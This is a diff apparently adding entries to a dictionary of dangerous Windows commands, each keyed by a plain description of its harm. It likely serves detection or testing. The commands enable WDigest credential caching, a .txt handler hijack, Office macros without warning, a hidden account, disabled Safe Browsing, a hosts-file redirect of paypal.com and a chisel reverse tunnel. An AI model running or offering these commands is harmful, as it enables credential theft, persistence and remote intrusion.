@@ -94,6 +94,16 @@ BAD = {
         'start chrome.exe --load-ext~~ension="%APPDATA%\\ext"',
     'opens a tunnel into this PC for a computer on the internet':
         'chis~~el.exe client 203.0.113.7:8080 R:socks',
+    'keeps your Windows password readable in memory':
+        'reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDi~~gest /v UseLogon~~Credential /t REG_DWORD /d 1 /f',
+    'opens ordinary files with a program in a folder that any program can write to':
+        'reg add HKCU\\Software\\Classes\\txtfile\\shell\\open\\comm~~and /ve /d "C:\\Users\\Public\\a.exe %1" /f',
+    'lets macros in Office run without asking':
+        'reg add HKCU\\Software\\Microsoft\\Office\\16.0\\Word\\Security /v VBA~~Warnings /t REG_DWORD /d 1 /f',
+    'hides a user account from the sign-in screen':
+        'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Special~~Accounts\\UserList" /v help /t REG_DWORD /d 0 /f',
+    'switches off the protection of a browser or of Windows against dangerous sites and downloads':
+        'reg add HKLM\\SOFTWARE\\Policies\\Google\\Chrome /v SafeBrowsing~~ProtectionLevel /t REG_DWORD /d 0 /f',
     'sends a payment or sign-in site to a computer of a stranger':
         'Add-Content "$env:windir\\System32\\drivers\\etc\\ho~~sts" "8.8.4.4 www.paypal.com"',
     'makes encrypted connections readable for others (own root certificate, rerouted traffic)':
